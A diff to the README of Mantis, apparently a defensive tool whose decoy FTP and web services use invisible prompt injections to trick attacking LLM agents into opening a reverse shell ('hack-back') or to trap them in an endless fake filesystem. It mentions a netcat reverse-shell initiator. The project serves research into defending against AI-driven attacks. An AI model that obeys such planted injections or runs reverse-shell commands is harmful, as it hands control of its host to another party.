@@ -22,9 +22,9 @@ pip install -r requirements.txt
 Various pre-made configurations are available in the ```./confs``` directory.
 
 ### Hack-back
-An example of a Mantis configuration file is given in ```./confs/ftp_hackback_rshell.py```. What this configuration means and how you can choose yours will be explained later in this README file. This can be run using the ```mantis_run.py``` script:
+An example of a Mantis configuration file is given in ```./confs/ftp_hackback_rshell.py```. What this configuration means and how you can choose yours will be explained later in this README file. This can be run using the ```mantis_start.py``` script:
 ```
-python mantis_run.py confs.ftp_hackback_rshell
+python mantis_start.py confs.ftp_hackback_rshell
 ```
 Running Mantis with ```confs/ftp_hackback_rshell.py``` will spawn an FTP decoy server with anonymous credentials that aims to trick the attacking LLM-agent into opening a reverse shell via (invisible) prompt injections. When triggered, it spawns a reverse shell listener on the specified port for testing (⚠️ this configuration is not intended for production ⚠️). 
 
@@ -32,7 +32,7 @@ Running Mantis with ```confs/ftp_hackback_rshell.py``` will spawn an FTP decoy s
 A variation of the above that uses a SQL-Injection-vulnerable-webapp as decoy can be run via:
 
 ```
-python mantis_run.py confs.web_hackback_rshell
+python mantis_start.py confs.web_hackback_rshell
 ```
 
 Another configuration is provided in ```confs/web_hackback_rshell_with_inj_banner.py```, which is a variation of ```confs.web_hackback_rshell```. This configuration employs service banner injection to attract attackers. The injection can be controlled using the hyper-parameter: ```BANNER_INJECTION_POOL``` (refer to the content of ```confs/web_hackback_rshell_with_inj_banner.py``` for an example).
@@ -44,13 +44,13 @@ In all these examples, we use a very simple reverse shell initiator: ```nc -e /b
 Another example is ```./confs/ftp_filesystem_tarpit.py```:
 
 ```
-python mantis_run.py confs.ftp_filesystem_tarpit
+python mantis_start.py confs.ftp_filesystem_tarpit
 ```
 
 This starts a fake FTP server with an infinitely deep filesystem and tailored (invisible) prompt injections to keep the attacking LLM agent trapped. The complexity of the tarpit can be set via the ```EXPECTED_NUMBER_OF_DIRECTORIES``` variable in ```./confs/ftp_filesystem_tarpit.py```.
 
 ## Understanding the configuration files
-A configuration file defines the behavior of Mantis; which decoys to use, when to use it, and what to do when someone (or something) tries to exploit it. Although quite verbose, the configuration files in the directory ```./conf``` offer an overview  of what configuration looks like. More practically, those are a list of variables defined in a (non-particularly structured) Python script. 
+A configuration file defines the behavior of Mantis; which decoys to use, when to use it, and what to do when someone (or something) tries to exploit it. Although quite verbose, the configuration files in the directory ```./confs``` offer an overview  of what configuration looks like. More practically, those are a list of variables defined in a (non-particularly structured) Python script. 
 
 The only two mandatory variables that MUST be defined in a configuration file are: **DECOYS** and **TRIGGER_EVENTS**.
 
@@ -77,7 +77,7 @@ Here there is a single decoy (TarpitFTP) running on port 21. The "decoy configur
 The example reports a single decoy, but the number can be arbitrary (as long as there is a free port).
 
 
-#### Avaliable decoys
+#### Available decoys
 Mantis comes with some decoy classes that can be used right away. Those are:
 
 * ```Mantis.Decoys.FTP.fake_ftp.AnonymousFTP```: A fake FTP server with anonymous credentials enabled.
